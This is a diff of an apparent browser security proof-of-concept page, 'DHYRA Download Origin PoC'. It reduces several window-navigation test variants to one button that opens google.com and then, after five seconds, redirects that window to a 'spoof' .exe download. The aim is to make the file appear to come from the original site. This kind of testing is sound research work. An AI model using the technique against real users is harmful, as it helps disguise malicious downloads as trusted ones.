@@ -1,9 +1,9 @@
-<!doctype html>
-<html lang="en">
+<!DOCTYPE html>
+<html>
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>DHYRA window.open test</title>
+  <title>DHYRA Download Origin PoC</title>
   <style>
     .button {
       background-color: #4CAF50;
@@ -21,77 +21,23 @@
 </head>
 <body>
   <script>
-    // Ganti URL ini sesuai endpoint pengujian milikmu.
-    const ORIGINAL_URL = 'https://google.com';
-    const DOWNLOAD_URL = 'http://cnfdnfial-ops.github.io/spoof/dummy.exe';
-    const DOWNLOAD_PATH = '/spoof/dummy.exe';
-    const DELAY_MS = 5000;
+    function a() {
+      // Open the initial page in a named window.
+      window.open('https://google.com', 'x');
 
-    function namedWindowOpen() {
-      window.open(ORIGINAL_URL, 'x');
+      // Navigate that same named window to the test download after 5 seconds.
       setTimeout(function () {
-        window.open(DOWNLOAD_URL, 'x');
-      }, DELAY_MS);
-    }
-
-    function namedWindowHref() {
-      const popup = window.open(ORIGINAL_URL, 'x');
-      setTimeout(function () {
-        if (popup && !popup.closed) popup.location.href = DOWNLOAD_URL;
-      }, DELAY_MS);
-    }
-
-    function namedWindowReplace() {
-      const popup = window.open(ORIGINAL_URL, 'x');
-      setTimeout(function () {
-        if (popup && !popup.closed) popup.location.replace(DOWNLOAD_URL);
-      }, DELAY_MS);
-    }
-
-    function namedWindowSelf() {
-      window.open(ORIGINAL_URL, 'x');
-      setTimeout(function () {
-        window.open(DOWNLOAD_URL, '_self');
-      }, DELAY_MS);
-    }
-
-    function currentLocationHref() {
-      setTimeout(function () {
-        window.location.href = DOWNLOAD_URL;
-      }, DELAY_MS);
-    }
-
-    function currentLocationReplace() {
-      setTimeout(function () {
-        window.location.replace(DOWNLOAD_URL);
-      }, DELAY_MS);
-    }
-
-    function namedWindowOrigin() {
-      const popup = window.open(ORIGINAL_URL, 'x');
-      setTimeout(function () {
-        if (popup && !popup.closed) {
-          const originURL = new URL(DOWNLOAD_PATH, window.location.origin).href;
-          popup.location.href = originURL;
-        }
-      }, DELAY_MS);
-    }
-
-    function directBlank() {
-      window.open(DOWNLOAD_URL, '_blank');
+        window.open('http://cnfdnfial-ops.github.io/spoof/dummy.exe', 'x');
+      }, 5000);
     }
   </script>
 
   <center>
-    <input type="button" class="button" value="window.open(url, 'x')" onclick="namedWindowOpen()">
-    <input type="button" class="button" value="popup.location.href" onclick="namedWindowHref()">
-    <input type="button" class="button" value="popup.location.replace()" onclick="namedWindowReplace()">
-    <input type="button" class="button" value="window.open(url, '_self')" onclick="namedWindowSelf()">
-    <input type="button" class="button" value="window.location.href" onclick="currentLocationHref()">
-    <input type="button" class="button" value="window.location.replace()" onclick="currentLocationReplace()">
-    <input type="button" class="button" value="window.location.origin" onclick="namedWindowOrigin()">
-    <input type="button" class="button" value="window.open(url, '_blank')" onclick="directBlank()">
+    <input
+      type="button"
+      class="button"
+      value="Download From Original Site"
+      onclick="a()">
   </center>
 </body>
 </html>
-
